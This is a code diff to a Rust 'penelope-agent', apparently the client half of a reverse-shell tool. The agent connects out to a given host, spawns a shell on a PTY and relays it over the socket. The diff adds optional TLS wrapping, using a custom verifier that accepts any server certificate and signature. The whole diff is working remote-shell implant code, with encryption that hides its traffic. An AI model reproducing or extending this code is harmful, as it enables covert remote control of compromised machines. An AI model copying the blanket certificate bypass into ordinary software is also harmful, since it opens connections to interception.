@@ -14,6 +14,7 @@
 use std::io::{Read, Write};
 use std::net::TcpStream;
 use std::os::unix::io::{AsRawFd, RawFd};
+use std::sync::Arc;
 
 use chacha20poly1305::aead::{Aead, KeyInit};
 use chacha20poly1305::ChaCha20Poly1305;
@@ -244,19 +245,216 @@ fn set_nonblock(fd: RawFd) {
 }
 
 // ---------------------------------------------------------------------
+// TLS client (self-signed server certs are accepted by design: the
+// handler generates its own certificate per session)
+// ---------------------------------------------------------------------
+
+#[derive(Debug)]
+struct NoVerify;
+
+impl rustls::client::danger::ServerCertVerifier for NoVerify {
+    fn verify_server_cert(
+        &self,
+        _end_entity: &rustls::pki_types::CertificateDer,
+        _intermediates: &[rustls::pki_types::CertificateDer],
+        _server_name: &rustls::pki_types::ServerName,
+        _ocsp_response: &[u8],
+        _now: rustls::pki_types::UnixTime,
+    ) -> Result<rustls::client::danger::ServerCertVerified, rustls::Error> {
+        Ok(rustls::client::danger::ServerCertVerified::assertion())
+    }
+
+    fn verify_tls12_signature(
+        &self,
+        _message: &[u8],
+        _cert: &rustls::pki_types::CertificateDer,
+        _dss: &rustls::DigitallySignedStruct,
+    ) -> Result<rustls::client::danger::HandshakeSignatureValid, rustls::Error> {
+        Ok(rustls::client::danger::HandshakeSignatureValid::assertion())
+    }
+
+    fn verify_tls13_signature(
+        &self,
+        _message: &[u8],
+        _cert: &rustls::pki_types::CertificateDer,
+        _dss: &rustls::DigitallySignedStruct,
+    ) -> Result<rustls::client::danger::HandshakeSignatureValid, rustls::Error> {
+        Ok(rustls::client::danger::HandshakeSignatureValid::assertion())
+    }
+
+    fn supported_verify_schemes(&self) -> Vec<rustls::SignatureScheme> {
+        vec![
+            rustls::SignatureScheme::RSA_PKCS1_SHA256,
+            rustls::SignatureScheme::ECDSA_NISTP256_SHA256,
+            rustls::SignatureScheme::ED25519,
+        ]
+    }
+}
+
+/// rustls client driven by hand over a blocking socket.
+struct TlsClient {
+    conn: rustls::ClientConnection,
+    sock: std::net::TcpStream,
+}
+
+impl TlsClient {
+    fn connect(sock: std::net::TcpStream) -> Result<Self, String> {
+        #[allow(deprecated)]
+        let config = rustls::ClientConfig::builder()
+            .dangerous()
+            .with_custom_certificate_verifier(Arc::new(NoVerify))
+            .with_no_client_auth();
+        let server_name =
+            "penelope.local"
+                .try_into()
+                .unwrap_or(rustls::pki_types::ServerName::IpAddress(
+                    rustls::pki_types::IpAddr::from(std::net::IpAddr::V4(
+                        std::net::Ipv4Addr::LOCALHOST,
+                    )),
+                ));
+        let conn = rustls::ClientConnection::new(Arc::new(config), server_name)
+            .map_err(|e| format!("tls client: {e}"))?;
+        Ok(TlsClient { conn, sock })
+    }
+
+    fn handshake(&mut self) -> Result<(), String> {
+        while self.conn.is_handshaking() {
+            if self.conn.wants_write() {
+                self.conn
+                    .write_tls(&mut self.sock)
+                    .map_err(|e| format!("tls write: {e}"))?;
+                continue;
+            }
+            if self.conn.wants_read() {
+                match self.conn.read_tls(&mut self.sock) {
+                    Ok(0) => return Err("tls handshake eof".to_string()),
+                    Ok(_) => {
+                        self.conn
+                            .process_new_packets()
+                            .map_err(|e| format!("tls handshake: {e}"))?;
+                    }
+                    Err(e) => return Err(format!("tls read: {e}")),
+                }
+            }
+        }
+        Ok(())
+    }
+
+    fn read(&mut self, buf: &mut [u8]) -> std::io::Result<usize> {
+        loop {
+            match self.conn.reader().read(buf) {
+                Ok(0) => {
+                    if self.conn.wants_write() {
+                        let _ = self.conn.write_tls(&mut self.sock);
+                    }
+                    match self.conn.read_tls(&mut self.sock) {
+                        Ok(0) => {
+                            let _ = self.conn.process_new_packets();
+                            return Ok(0);
+                        }
+                        Ok(_) => {
+                            self.conn
+                                .process_new_packets()
+                                .map_err(|e| std::io::Error::other(format!("tls: {e}")))?;
+                        }
+                        Err(e) => return Err(e),
+                    }
+                }
+                Ok(n) => return Ok(n),
+                Err(e) => return Err(e),
+            }
+        }
+    }
+
+    fn write(&mut self, buf: &[u8]) -> std::io::Result<usize> {
+        let n = self.conn.writer().write(buf).unwrap_or(0);
+        while self.conn.wants_write() {
+            match self.conn.write_tls(&mut self.sock) {
+                Ok(0) => break,
+                Ok(_) => {}
+                Err(e) => return Err(e),
+            }
+        }
+        Ok(n)
+    }
+}
+
+/// Socket abstraction for the main loop: plain TCP or TLS.
+enum Sock {
+    Plain(std::net::TcpStream),
+    Tls(Box<TlsClient>),
+}
+
+impl Sock {
+    fn read(&mut self, buf: &mut [u8]) -> std::io::Result<usize> {
+        match self {
+            Sock::Plain(s) => s.read(buf),
+            Sock::Tls(t) => t.read(buf),
+        }
+    }
+
+    fn write(&mut self, buf: &[u8]) -> std::io::Result<usize> {
+        match self {
+            Sock::Plain(s) => s.write(buf),
+            Sock::Tls(t) => t.write(buf),
+        }
+    }
+
+    fn flush_all(&mut self) -> std::io::Result<()> {
+        match self {
+            Sock::Plain(s) => s.flush(),
+            Sock::Tls(t) => {
+                while t.conn.wants_write() {
+                    match t.conn.write_tls(&mut t.sock) {
+                        Ok(0) => break,
+                        Ok(_) => {}
+                        Err(e) => return Err(e),
+                    }
+                }
+                Ok(())
+            }
+        }
+    }
+
+    fn raw_fd(&self) -> RawFd {
+        match self {
+            Sock::Plain(s) => s.as_raw_fd(),
+            Sock::Tls(t) => t.sock.as_raw_fd(),
+        }
+    }
+}
+
+// ---------------------------------------------------------------------
 // Main event loop
 // ---------------------------------------------------------------------
 
-fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8]) -> Result<(), String> {
+fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8], tls: bool) -> Result<(), String> {
     let stream = TcpStream::connect((host, port)).map_err(|e| e.to_string())?;
     stream.set_nodelay(true).ok();
-    let _ = stream.set_nonblocking(true);
-    let mut sock = stream;
+    let _ = stream.set_nonblocking(false);
+    let mut sock: Sock = if tls {
+        let client = TlsClient::connect(stream)?;
+        Sock::Tls(Box::new(client))
+    } else {
+        Sock::Plain(stream)
+    };
+    if tls {
+        if let Sock::Tls(t) = &mut sock {
+            t.handshake()?;
+        }
+    }
 
     let cipher = key.map(|pass| Cipher::new(pass, salt));
-    // Handshake banner goes out in plaintext before any framing.
-    if sock.write_all(BANNER).is_err() {
-        return Err("banner send failed".to_string());
+    // Handshake banner goes out before any framing (still plaintext).
+    let mut banner = BANNER.to_vec();
+    while !banner.is_empty() {
+        match sock.write(&banner) {
+            Ok(0) => return Err("banner send failed".to_string()),
+            Ok(n) => {
+                banner.drain(..n);
+            }
+            Err(e) => return Err(format!("banner send failed: {e}")),
+        }
     }
 
     // PTY master + child shell.
@@ -343,12 +541,14 @@ fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8]) -> Result<(), Stri
             match sock.write(&out) {
                 Ok(n) => {
                     out.drain(..n);
+                    let _ = sock.flush_all();
                 }
                 Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock => {}
                 Err(_) => return Err("socket write failed".to_string()),
             }
         }
-        let mut fds: Vec<(RawFd, u16)> = vec![(sock.as_raw_fd(), 0), (master, 1)];
+        let sock_fd = sock.raw_fd();
+        let mut fds: Vec<(RawFd, u16)> = vec![(sock_fd, 0), (master, 1)];
         for p in &procs {
             fds.push((p.stdout_fd, 2));
             fds.push((p.stderr_fd, 3));
@@ -369,7 +569,7 @@ fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8]) -> Result<(), Stri
             if pfd.revents & libc::POLLIN == 0 {
                 continue;
             }
-            if pfd.fd == sock.as_raw_fd() {
+            if pfd.fd == sock_fd {
                 let mut buf = [0u8; NET_BUF_SIZE];
                 match sock.read(&mut buf) {
                     Ok(0) => return Err("connection closed".to_string()),
@@ -590,7 +790,7 @@ fn whoami_short() -> String {
 fn main() {
     let args: Vec<String> = std::env::args().collect();
     if args.len() < 3 {
-        eprintln!("usage: penelope-agent <host> <port> [passphrase] [salt-hex]");
+        eprintln!("usage: penelope-agent <host> <port> [--tls] [passphrase] [salt-hex]");
         std::process::exit(2);
     }
     let host = args[1].clone();
@@ -598,9 +798,18 @@ fn main() {
         eprintln!("invalid port");
         std::process::exit(2);
     });
-    let key = args.get(3).cloned();
-    let salt = args
-        .get(4)
+    let mut positional: Vec<String> = Vec::new();
+    let mut tls = false;
+    for a in args.iter().skip(3) {
+        if a == "--tls" {
+            tls = true;
+        } else {
+            positional.push(a.clone());
+        }
+    }
+    let key = positional.first().cloned();
+    let salt = positional
+        .get(1)
         .map(|hex| {
             let mut out = Vec::new();
             let bytes = hex.as_bytes();
@@ -614,7 +823,7 @@ fn main() {
             out
         })
         .unwrap_or_else(|| vec![0u8; 16]);
-    if let Err(e) = run(&host, port, key.as_deref(), &salt) {
+    if let Err(e) = run(&host, port, key.as_deref(), &salt, tls) {
         eprintln!("agent: {e}");
         std::process::exit(1);
     }
